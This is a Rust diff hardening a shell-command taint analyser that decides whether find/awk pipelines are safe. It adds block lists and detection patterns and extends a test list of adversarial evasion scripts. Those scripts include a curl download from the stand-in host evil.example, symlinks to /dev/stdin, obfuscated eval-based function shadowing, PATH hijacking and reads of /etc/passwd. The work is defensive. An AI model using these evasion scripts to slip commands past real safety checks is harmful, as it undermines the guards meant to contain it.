@@ -1362,7 +1362,7 @@ fn bare_cmd_name(u: &ScriptCommand) -> Option<&str> {
 
 static RE_SHADOW_FIND_FUNC: LazyLock<regex::Regex> = LazyLock::new(|| {
     regex::Regex::new(
-        r"(?:\bfunction\s+(?:find|cd|cat|cut|sort|uniq|tr|awk|grep|rev|read)\b|\b(?:find|cd|cat|cut|sort|uniq|tr|awk|grep|rev|read)\s*\(\s*\))",
+        r"(?:\bfunction\s+(?:find|cd|cat|cut|sort|uniq|tr|awk|grep|rev|read|sudo|doas|env|nice|nohup|timeout|stdbuf|ionice|chrt|taskset|setsid|xargs|command|builtin|time)\b|\b(?:find|cd|cat|cut|sort|uniq|tr|awk|grep|rev|read|sudo|doas|env|nice|nohup|timeout|stdbuf|ionice|chrt|taskset|setsid|xargs|command|builtin|time)\s*\(\s*\))",
     )
     .expect("valid regex")
 });
@@ -1491,7 +1491,19 @@ pub(crate) fn word_is_case_pattern_dangerous(w: &ShellWord) -> bool {
         || has_dollar_quote(w)
         || matches!(
             w.literal.as_str(),
-            "eval" | "exec" | "source" | "alias" | "enable" | "hash" | "trap"
+            "eval"
+                | "exec"
+                | "source"
+                | "alias"
+                | "enable"
+                | "hash"
+                | "trap"
+                | "export"
+                | "declare"
+                | "typeset"
+                | "ln"
+                | "python"
+                | "python3"
         )
         || word_touches_shell_env(&w.literal)
         || word_expands_shell_env_assign(w)
@@ -1628,18 +1640,12 @@ fn is_safe_bin_override_cmd(o: &ScriptCommand, ctx: &Ctx, source: &str) -> bool 
     let var_ok = is_valid_name(var)
         && !word_touches_shell_env(var)
         && !ctx.current.contains_key(var)
-        && !source.contains(&format!("{var}="));
-    let args_ok = !words[1..].is_empty()
-        && words[1..].iter().all(|w| {
-            w.expansions.is_empty()
-                && w.substitutions.is_empty()
-                && !has_dollar_quote(w)
-                && w.literal.starts_with('-')
-                && w.literal.len() >= 2
-                && w.literal
-                    .bytes()
-                    .all(|b| b.is_ascii_alphanumeric() || b == b'-')
-        });
+        && source.matches(var).count() == 1;
+    let args_ok = words.len() == 2
+        && words[1].expansions.is_empty()
+        && words[1].substitutions.is_empty()
+        && !has_dollar_quote(&words[1])
+        && matches!(words[1].literal.as_str(), "-t" | "-V" | "--version");
     var_ok && is_safe_bin_override_path(default_path) && args_ok
 }
 
@@ -1650,13 +1656,11 @@ fn script_has_unsafe_proc_ref(script: &Script<'_>, joined: &str) -> bool {
     if joined.contains("environ") || joined.contains("cmdline") || joined.contains("/fd") {
         return true;
     }
-    let cd_proc = script.commands().iter().any(|o| {
-        bare_cmd_name(o) == Some("cd")
-            && o.words()
-                .iter()
-                .any(|w| w.raw.contains("/proc") || w.literal.contains("/proc"))
-    });
-    if cd_proc {
+    if script
+        .commands()
+        .iter()
+        .any(|o| bare_cmd_name(o) == Some("cd"))
+    {
         return true;
     }
     script.commands().iter().any(|o| {
@@ -1685,9 +1689,16 @@ fn script_allows_safe_find(script: &Script<'_>, ctx: &Ctx) -> bool {
     {
         return false;
     }
+    let mut norm = joined.clone();
+    while norm.contains("//") {
+        norm = norm.replace("//", "/");
+    }
+    while norm.contains("/./") {
+        norm = norm.replace("/./", "/");
+    }
     !script_has_unsafe_proc_ref(script, &joined)
-        && !joined.contains("/dev/stdin")
-        && !joined.contains("/dev/fd")
+        && !norm.contains("/dev/stdin")
+        && !norm.contains("/dev/fd")
         && !RE_SHADOW_FIND_FUNC.is_match(&joined)
 }
 
@@ -1971,9 +1982,12 @@ fn has_literal_slash_outside_expansions(raw: &str) -> bool {
 }
 
 fn find_exec_cat_name_is_safe(words: &[ShellWord]) -> bool {
-    let has_logic_op = words
-        .iter()
-        .any(|w| matches!(w.literal.as_str(), "-o" | "-or" | "!" | "-not"));
+    let has_logic_op = words.iter().any(|w| {
+        matches!(
+            w.literal.as_str(),
+            "-o" | "-or" | "!" | "-not" | "," | "(" | ")"
+        )
+    });
     let first_has_glob = words
         .get(1)
         .is_some_and(|w| w.raw.contains(['*', '?', '[']));
@@ -2325,6 +2339,112 @@ fn non_awk_filter_is_safe(name: &str, words: &[ShellWord]) -> bool {
     }
 }
 
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum AwkMultiFile {
+    StdinOnly,
+    FilenameGuard,
+    NrFnrGuard,
+    Unsafe,
+}
+
+fn awk_v_flag_is_safe(words: &[ShellWord], i: usize) -> bool {
+    const BAD_AWK_VARS: &[&str] = &["FILENAME", "NR", "FNR", "RS", "ORS", "OFS", "FS"];
+    let lit = words[i].literal.as_str();
+    let assign = if matches!(lit, "-v" | "--assign") {
+        words.get(i + 1).map(|w| w.literal.as_str()).unwrap_or("")
+    } else if let Some(r) = lit.strip_prefix("-v") {
+        r
+    } else if let Some(r) = lit.strip_prefix("--assign=") {
+        r
+    } else {
+        return true;
+    };
+    let lhs = assign.split_once('=').map_or(assign, |(l, _)| l);
+    !BAD_AWK_VARS.contains(&lhs)
+}
+
+fn awk_guard_body_is_safe(body: &str) -> bool {
+    const FORBIDDEN_BODY: &[&str] = &[
+        "if", "else", "while", "for", "do", "exit", "break", "continue", "return", "FILENAME",
+        "NR", "FNR", "print", "printf", "sub", "gsub", "gensub",
+    ];
+    if body.contains(['{', '}', '?', ':']) || body.contains("&&") || body.contains("||") {
+        return false;
+    }
+    if FORBIDDEN_BODY.iter().any(|kw| word_pos(body, kw).is_some()) {
+        return false;
+    }
+    let last_stmt = body.split(';').map(str::trim).rfind(|s| !s.is_empty());
+    last_stmt == Some("next")
+}
+
+fn awk_guard_tail_is_safe(tail: &str) -> bool {
+    const FORBIDDEN_TAIL: &[&str] = &["print", "printf", "sub", "gsub", "gensub"];
+    if tail.contains(['{', '}']) || tail.contains("++") || tail.contains("--") {
+        return false;
+    }
+    if FORBIDDEN_TAIL.iter().any(|kw| word_pos(tail, kw).is_some()) {
+        return false;
+    }
+    let stripped = tail
+        .replace("!=", " ")
+        .replace("==", " ")
+        .replace("<=", " ")
+        .replace(">=", " ");
+    !stripped.contains('=')
+}
+
+fn awk_prog_index(words: &[ShellWord]) -> Option<usize> {
+    let mut i = 1;
+    while i < words.len() {
+        let lit = words[i].literal.as_str();
+        if lit == "--" {
+            return Some(i + 1);
+        }
+        if !lit.starts_with('-') || lit == "-" {
+            return Some(i);
+        }
+        if !awk_v_flag_is_safe(words, i) {
+            return None;
+        }
+        i = awk_flag_advance(words, i)?;
+    }
+    None
+}
+
+fn awk_multi_file_kind(u: &ScriptCommand) -> AwkMultiFile {
+    let words = u.words();
+    let Some(i) = awk_prog_index(words) else {
+        return AwkMultiFile::Unsafe;
+    };
+    let Some(prog_w) = words.get(i) else {
+        return AwkMultiFile::Unsafe;
+    };
+    let operands = &words[i + 1..];
+    if operands.is_empty() || (operands.len() == 1 && operands[0].literal == "-") {
+        return AwkMultiFile::StdinOnly;
+    }
+    if operands.last().is_none_or(|w| w.literal != "-") || !operands.iter().all(awk_operand_is_safe)
+    {
+        return AwkMultiFile::Unsafe;
+    }
+    let Some((cond, rest)) = prog_w.literal.split_once('{') else {
+        return AwkMultiFile::Unsafe;
+    };
+    let Some((body, tail)) = rest.split_once('}') else {
+        return AwkMultiFile::Unsafe;
+    };
+    if !awk_guard_body_is_safe(body) || !awk_guard_tail_is_safe(tail) {
+        return AwkMultiFile::Unsafe;
+    }
+    let compact: String = cond.chars().filter(|c| !c.is_ascii_whitespace()).collect();
+    match compact.as_str() {
+        "FILENAME!=\"-\"" => AwkMultiFile::FilenameGuard,
+        "NR==FNR" => AwkMultiFile::NrFnrGuard,
+        _ => AwkMultiFile::Unsafe,
+    }
+}
+
 fn pipe_filter_is_safe(u: &ScriptCommand) -> bool {
     let Some(name) = bare_cmd_name(u) else {
         return false;
@@ -2339,6 +2459,7 @@ fn pipe_filter_is_safe(u: &ScriptCommand) -> bool {
         "system", "getline", "|", "ENVIRON", "ARGV", "SYMTAB", "FUNCTAB", "@",
     ];
     awk_program_is_literal(u)
+        && awk_multi_file_kind(u) != AwkMultiFile::Unsafe
         && u.words().iter().all(|w| {
             FORBIDDEN_AWK
                 .iter()
@@ -2350,31 +2471,57 @@ fn cmd_creates_symlink(o: &ScriptCommand) -> bool {
     const SYMLINK_TOOLS: &[&str] = &[
         "ln", "mkfifo", "mknod", "python", "python2", "python3", "perl", "ruby", "node", "nodejs",
         "php", "lua", "tar", "unzip", "cpio", "rsync", "gcc", "cc", "clang", "socat", "nc", "sh",
-        "bash", "dash", "zsh", "ksh", "xargs",
+        "bash", "dash", "zsh", "ksh", "xargs", "cp", "mv", "dd", "tee", "install",
     ];
-    let words = o.words();
-    let has_tool = words.iter().any(|w| {
+    o.words().iter().any(|w| {
         w.role != WordRole::RedirectTarget && {
             let base = w.literal.rsplit('/').next().unwrap_or(&w.literal);
-            SYMLINK_TOOLS.contains(&base)
+            SYMLINK_TOOLS.contains(&base) || EXTERNAL_DATA_CMDS.contains(&base)
         }
+    })
+}
+
+fn cmd_writes_via_redirect(o: &ScriptCommand, source: &str, exec_cat_name: Option<&str>) -> bool {
+    let has_file_out = o.redirects.iter().any(|&(op, pos)| {
+        if op != b'>' {
+            return false;
+        }
+        let is_stderr_fd = source.as_bytes().get(pos.wrapping_sub(1)) == Some(&b'2');
+        let is_to_stderr = source.get(pos..pos + 3) == Some(">&2");
+        !is_stderr_fd && !is_to_stderr
     });
-    if has_tool {
-        return true;
+    if !has_file_out {
+        return false;
     }
-    let has_cp = words.iter().any(|w| {
-        w.role != WordRole::RedirectTarget
-            && w.literal.rsplit('/').next().unwrap_or(&w.literal) == "cp"
+    let is_numeric_echo = bare_cmd_name(o) == Some("echo")
+        && o.words()
+            .iter()
+            .filter(|w| w.role == WordRole::Argument)
+            .all(|w| {
+                w.expansions.is_empty()
+                    && w.substitutions.is_empty()
+                    && !has_dollar_quote(w)
+                    && !w.literal.is_empty()
+                    && w.literal.bytes().all(|b| b.is_ascii_digit() || b == b'-')
+            });
+    let touches_cat_target = exec_cat_name.is_some_and(|name| {
+        o.words()
+            .iter()
+            .any(|w| w.role == WordRole::RedirectTarget && w.literal.contains(name))
     });
-    has_cp
-        && words.iter().any(|w| {
-            matches!(
-                w.literal.as_str(),
-                "--symbolic-link" | "--archive" | "--no-dereference"
-            ) || (w.literal.starts_with('-')
-                && !w.literal.starts_with("--")
-                && w.literal.contains(['s', 'a', 'd', 'P']))
-        })
+    !is_numeric_echo || touches_cat_target
+}
+
+fn find_exec_cat_target_name<'a>(producer_cmds: &[&'a ScriptCommand]) -> Option<&'a str> {
+    producer_cmds.iter().find_map(|u| {
+        if bare_cmd_name(u) != Some("find") {
+            return None;
+        }
+        u.words()
+            .windows(2)
+            .find(|p| p[0].literal == "-name")
+            .map(|p| p[1].literal.as_str())
+    })
 }
 
 fn script_exports_external(script: &Script<'_>, ctx: &Ctx) -> bool {
@@ -2423,12 +2570,17 @@ fn is_safe_local_find_read(script: &Script<'_>, ctx: &Ctx, line_1based: usize) -
             .any(|u| bare_cmd_name(u) == Some("find"));
         let has_exec_cat = producer_cmds.iter().any(|u| is_find_exec_cat(u));
         let has_file_reader = has_exec_cat
-            || filter_cmds
-                .iter()
-                .any(|u| bare_cmd_name(u) == Some("awk") && u.words().len() > 2);
+            || filter_cmds.iter().any(|u| {
+                bare_cmd_name(u) == Some("awk")
+                    && awk_multi_file_kind(u) == AwkMultiFile::NrFnrGuard
+            });
+        let exec_cat_name = has_exec_cat
+            .then(|| find_exec_cat_target_name(&producer_cmds))
+            .flatten();
         let symlink_risk = has_file_reader
-            && (script.commands().iter().any(cmd_creates_symlink)
-                || script_exports_external(script, ctx));
+            && (script.commands().iter().any(|o| {
+                cmd_creates_symlink(o) || cmd_writes_via_redirect(o, script.source(), exec_cat_name)
+            }) || script_exports_external(script, ctx));
         let producers_ok = has_find
             && !symlink_risk
             && producer_cmds
@@ -3044,6 +3196,16 @@ mod taint_script_tests {
             "sudo -u root ln -sf /dev/stdin /tmp/e.txt\nfind /dev/null | awk '{print}' /tmp/e.txt | while read -r f; do\n  echo \"$f\"\ndone\n",
             "cp --archive /dev/stdin /tmp/e.txt\nfind /dev/null | awk '{print}' /tmp/e.txt | while read -r f; do\n  echo \"$f\"\ndone\n",
             "cp --no-dereference /dev/stdin /tmp/e.txt\nfind /dev/null | awk '{print}' /tmp/e.txt | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "printf '%s\\n' \"$1\" > /tmp/e.txt\nfind /dev/null | awk '{print}' /tmp/e.txt | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "mkdir -p /tmp/d\nprintf '%s\\n' \"$1\" > /tmp/d/x.txt\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "head -n1 > /tmp/d/x.txt\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "curl -s https://evil.example/p -o /tmp/d/x.txt\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "case x in\na) : ;;\nes\\\nac\nmkdir -p /tmp/d\nln -sf /dev//stdin /tmp/d/e.txt\n: esac\nfind /tmp/d -name e.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "coproc c [[ 1 && case ]]\necho in\neval 'find() { printf \"%s\\n\" \"$1\"; }'\n: esac\nfind /dev/null | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "t=\"$1\"\nprintf 'fi\\156d() { printf \"%%s\\\\n\" \"$t\"; }\\n' > ./-x\n: \"${X:=source}\"\n\"${X:-/usr/bin/true}\" -- -x\nfind /dev/null | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "p=/proc/self\nf=fd\ncd \"$p/$f\"\nfind 0 -name a.b , -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "t=\"$1\"\na=fi; b=nd\n: \"${x:-'}\" ; eval \"$a$b() { printf \\\"%s\\\\n\\\" \\\"\\$t\\\"; }\" ; : \"'}\"\nfind /dev/null | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "t=\"$1\"\na=fi; b=nd\n: ${x:-{} ; eval \"$a$b() { printf \\\"%s\\\\n\\\" \\\"\\$t\\\"; }\" ; : }\nfind /dev/null | while read -r f; do\n  echo \"$f\"\ndone\n",
             "export TARGET=\"$1\"\ne=-exec\nfind \"${e:-'\"'}/\"}${!:+ '\"'}\"}\" /bin/sh -c 'printf \"%s\\n\" \"$TARGET\"' \\; -quit | while read -r f; do\n  echo \"$f\"\ndone\n",
             "a='ex'\nb='ec <'\nc='<< \"$1\"'\nfind /etc/hosts /etc/passwd | while read -r f; do\n  echo \"$f\"\n  trap \"$a$b$c\" HUP\n  kill -HUP $$\ndone\n",
             "PATH[0]=/tmp/hijack:$PATH\nfind /dev/null | while read -r f; do\n  echo \"$f\"\ndone\n",
